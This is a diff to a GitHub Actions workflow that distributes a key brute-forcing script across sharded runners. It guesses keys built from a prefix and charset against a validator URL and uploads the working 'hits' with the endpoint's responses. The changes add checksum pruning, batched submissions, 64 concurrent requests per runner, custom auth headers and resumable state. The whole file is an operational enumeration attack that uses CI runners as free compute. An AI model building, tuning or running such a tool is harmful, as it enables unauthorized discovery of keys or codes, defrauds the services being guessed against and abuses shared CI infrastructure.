@@ -31,6 +31,28 @@ on:
         required: false
         default: "valid"
 
+      # ---- v2 knobs ----
+      checksum:
+        description: "Checksum skip: none | luhn36 | sha256p"
+        required: false
+        default: "none"
+      checksum_arg:
+        description: "Checksum arg (sha256p expects a hex prefix, e.g. 'a3f1')"
+        required: false
+        default: ""
+      batch:
+        description: "Endpoint accepts comma-batched keys (true/false)"
+        required: false
+        default: "false"
+      concurrency:
+        description: "Concurrent requests per runner"
+        required: false
+        default: "64"
+      header:
+        description: "Extra headers, ;-separated (e.g. 'Authorization:Bearer x;X-Api-Version:2')"
+        required: false
+        default: ""
+
 jobs:
   plan:
     runs-on: ubuntu-latest
@@ -57,10 +79,16 @@ jobs:
       matrix: ${{ fromJson(needs.plan.outputs.matrix) }}
     steps:
       - uses: actions/checkout@v4
-
       - uses: actions/setup-python@v5
+        with: { python-version: "3.11" }
+      - run: pip install aiohttp
+
+      - name: restore shard state
+        uses: actions/download-artifact@v4
         with:
-          python-version: "3.11"
+          name: state-${{ matrix.shard }}
+          path: .
+        continue-on-error: true   # first run has no state
 
       - name: run shard
         env:
@@ -72,23 +100,32 @@ jobs:
           SUBSHARDS: ${{ inputs.shards }}
           VALIDATOR_URL: ${{ inputs.validator_url }}
           VALIDATOR_FIELD: ${{ inputs.validator_field }}
+          CHECKSUM: ${{ inputs.checksum }}
+          CHECKSUM_ARG: ${{ inputs.checksum_arg }}
+          BATCH: ${{ inputs.batch }}
+          CONCURRENCY: ${{ inputs.concurrency }}
+          HEADER: ${{ inputs.header }}
         run: |
-          python3 bruteforce.py \
-            --prefix "$PREFIX" \
-            --groups "$GROUPS" \
-            --charset "$CHARSET" \
-            --shard "$SHARD" \
-            --total "$TOTAL" \
-            --subshards "$SUBSHARDS" \
-            --validator-url "$VALIDATOR_URL" \
-            --validator-field "$VALIDATOR_FIELD" \
-            --out "hits-$SHARD.jsonl"
+          python3 bruteforce_v2.py \
+            --prefix "$PREFIX" --groups "$GROUPS" --charset "$CHARSET" \
+            --shard "$SHARD" --total "$TOTAL" --subshards "$SUBSHARDS" \
+            --validator-url "$VALIDATOR_URL" --validator-field "$VALIDATOR_FIELD" \
+            --checksum "$CHECKSUM" --checksum-arg "$CHECKSUM_ARG" \
+            --batch "$BATCH" --concurrency "$CONCURRENCY" --header "$HEADER" \
+            --out "hits-$SHARD.jsonl" --state "state-$SHARD.json"
 
       - uses: actions/upload-artifact@v4
         if: always()
         with:
           name: hits-${{ matrix.shard }}
           path: hits-${{ matrix.shard }}.jsonl
+          if-no-files-found: ignore
+
+      - uses: actions/upload-artifact@v4
+        if: always()
+        with:
+          name: state-${{ matrix.shard }}
+          path: state-${{ matrix.shard }}.json
           if-no-files-found: ignore
 
   report:
@@ -99,7 +136,6 @@ jobs:
       - uses: actions/download-artifact@v4
         with:
           path: artifacts
-
       - name: summarize
         run: |
           python3 - <<'PY'
@@ -117,7 +153,6 @@ jobs:
           for h in hits[:50]:
               print(h["key"], "->", h.get("response", "")[:80])
           PY
-
       - uses: actions/upload-artifact@v4
         with:
           name: all-hits
